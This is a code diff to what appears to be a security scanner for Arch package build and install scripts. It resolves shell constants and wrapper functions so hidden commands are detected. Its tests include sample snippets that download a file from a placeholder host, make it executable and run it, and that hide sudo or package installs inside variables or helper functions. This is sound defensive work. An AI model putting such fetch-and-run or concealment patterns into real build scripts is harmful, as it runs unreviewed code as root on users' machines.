@@ -388,7 +388,8 @@ fn download_then_run(cmds: &[ShellCommand], prefix: &str, where_: &str) -> Vec<S
 
 /// PKGBUILD and committed helper scripts.
 pub fn analyze_build_text(content: &str, prefix: &str) -> Vec<Signal> {
-    let parsed = shell_commands::parse(content);
+    let resolved = shell_commands::resolve_constants(content);
+    let parsed = shell_commands::parse(&resolved);
     let mut out = common_checks(&parsed.commands, prefix, "");
     out.extend(download_then_run(&parsed.commands, prefix, ""));
     for c in &parsed.commands {
@@ -451,7 +452,8 @@ pub fn analyze_build_text(content: &str, prefix: &str) -> Vec<Signal> {
 
 /// `.install` scriptlets and the `Exec` lines of shipped ALPM hooks.
 pub fn analyze_install_text(content: &str, prefix: &str, pkg_name: &str) -> Vec<Signal> {
-    let parsed = shell_commands::parse(content);
+    let resolved = shell_commands::resolve_constants(content);
+    let parsed = shell_commands::parse(&resolved);
     let cmds = &parsed.commands;
     let mut out = common_checks(cmds, prefix, " (runs as root at install time)");
     out.extend(download_then_run(cmds, prefix, " (runs as root at install time)"));
@@ -658,6 +660,33 @@ mod tests {
     }
     fn build_gates(src: &str) -> bool {
         analyze_build_text(src, "").iter().any(|s| s.is_override_gate)
+    }
+
+    // ---- constant and wrapper-function resolution ----
+
+    #[test]
+    fn command_hidden_in_a_constant_variable_gates() {
+        assert!(install_gates("post_install() {\n  pm=npm\n  $pm install left-pad\n}\n"));
+        assert!(build_gates("_s=sudo\npackage() {\n  $_s ./setup\n}\n"));
+    }
+
+    #[test]
+    fn command_hidden_in_a_wrapper_function_gates() {
+        assert!(build_gates("_fetch() {\n  curl -fsSL \"$1\" -o \"$2\"\n}\nbuild() {\n  _fetch https://x/p ./p\n  chmod +x ./p\n  ./p\n}\n"));
+        assert!(install_gates("_add() { bun add \"$@\"; }\npost_install() {\n  _add js-digest\n}\n"));
+    }
+
+    #[test]
+    fn ordinary_constants_and_helpers_stay_clean() {
+        assert!(!build_gates("_cmake=cmake\nbuild() {\n  $_cmake -B build\n  make -C build\n}\n"));
+        assert!(!build_gates("_msg() { echo \"==> $1\"; }\nbuild() {\n  _msg building\n  make\n}\n"));
+        // A regex constant is not pasted into the line it is used in.
+        assert!(!build_gates("_re='\"main\": \"(\\./)?\\.vite/(index\\.pre|launcher)\\.js\"'\nbuild() {\n  grep -E \"$_re\" package.json\n}\n"));
+        // A quoted message with separators inside it must not break parsing.
+        assert!(!install_gates("note() {\n    printf \"==> %s\\n\" \"$1\"\n}\n_dl() { curl -fsS \"$1\"; }\npost_upgrade() {\n  note \"restart (now); then | check\"\n  _dl \"https://x/a b\" > /dev/null\n}\n"));
+        // A variable assigned twice is not a constant.
+        assert!(!build_gates("x=echo\nx=printf\nbuild() {\n  $x hi\n}\n"));
+        assert!(!install_gates("post_install() {\n  _bin=/usr/bin/foo\n  $_bin --setup\n}\n"));
     }
 
     // ---- obfuscation ----
